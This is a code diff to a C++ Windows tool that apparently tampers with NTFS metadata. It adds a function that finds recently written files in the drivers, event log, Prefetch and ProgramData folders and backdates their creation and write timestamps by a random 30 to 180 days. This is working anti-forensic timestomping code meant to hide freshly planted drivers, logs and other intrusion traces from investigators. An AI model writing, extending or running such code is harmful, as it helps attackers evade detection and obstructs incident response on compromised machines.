@@ -1,9 +1,12 @@
 #include "mft.h"
 #include <windows.h>
 #include <winioctl.h>
+#include <bcrypt.h>
 #include <stdio.h>
 #include <string>
 #include <vector>
+
+#pragma comment(lib, "bcrypt.lib")
 
 // NTFS structures
 #pragma pack(push, 1)
@@ -145,6 +148,71 @@ static bool PatchMftTimestamps(HANDLE hVol, bool dryRun) {
     }
 
     return false;
+}
+
+bool NormalizeSuspiciousFileTimes(bool dryRun) {
+    static const wchar_t* kDirs[] = {
+        L"%WINDIR%\\System32\\drivers",
+        L"%WINDIR%\\System32\\winevt\\Logs",
+        L"%WINDIR%\\Prefetch",
+        L"%ProgramData%",
+    };
+
+    SYSTEMTIME st;
+    GetSystemTime(&st);
+    FILETIME ftNow;
+    SystemTimeToFileTime(&st, &ftNow);
+    ULONGLONG nowUll = ((ULONGLONG)ftNow.dwHighDateTime << 32) | ftNow.dwLowDateTime;
+    const ULONGLONG k7Days = 7ULL * 24 * 3600 * 10000000ULL;
+
+    int patched = 0;
+    for (auto& tpl : kDirs) {
+        wchar_t dir[MAX_PATH];
+        ExpandEnvironmentStringsW(tpl, dir, MAX_PATH);
+        wchar_t pattern[MAX_PATH];
+        swprintf_s(pattern, L"%s\\*", dir);
+
+        WIN32_FIND_DATAW fd;
+        HANDLE hFind = FindFirstFileW(pattern, &fd);
+        if (hFind == INVALID_HANDLE_VALUE) continue;
+
+        do {
+            if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
+
+            ULONGLONG lastWrite = ((ULONGLONG)fd.ftLastWriteTime.dwHighDateTime << 32)
+                                 | fd.ftLastWriteTime.dwLowDateTime;
+            if (nowUll < lastWrite || nowUll - lastWrite > k7Days) continue;
+
+            // Random shift: [30, 180] days back
+            DWORD randDays;
+            BCryptGenRandom(nullptr, (BYTE*)&randDays, sizeof(randDays),
+                BCRYPT_USE_SYSTEM_PREFERRED_RNG);
+            randDays = 30 + (randDays % 151);
+            ULONGLONG shift = (ULONGLONG)randDays * 24 * 3600 * 10000000ULL;
+            ULONGLONG newTs = lastWrite - shift;
+            FILETIME ftNew = { (DWORD)(newTs & 0xFFFFFFFF), (DWORD)(newTs >> 32) };
+
+            patched++;
+            if (dryRun) continue;
+
+            wchar_t path[MAX_PATH];
+            swprintf_s(path, L"%s\\%s", dir, fd.cFileName);
+            HANDLE hFile = CreateFileW(path, FILE_WRITE_ATTRIBUTES,
+                FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                nullptr, OPEN_EXISTING, FILE_FLAG_BACKUP_SEMANTICS, nullptr);
+            if (hFile != INVALID_HANDLE_VALUE) {
+                SetFileTime(hFile, &ftNew, nullptr, &ftNew); // creation + write
+                CloseHandle(hFile);
+            } else {
+                patched--; // couldn't open — don't count it
+            }
+        } while (FindNextFileW(hFind, &fd));
+
+        FindClose(hFind);
+    }
+
+    wprintf(L"%s %d file timestamps normalized\n", dryRun ? L"[DRY]" : L"[OK]", patched);
+    return patched > 0;
 }
 
 bool PatchNtfsMetadata(const std::wstring& volumePath, bool dryRun) {
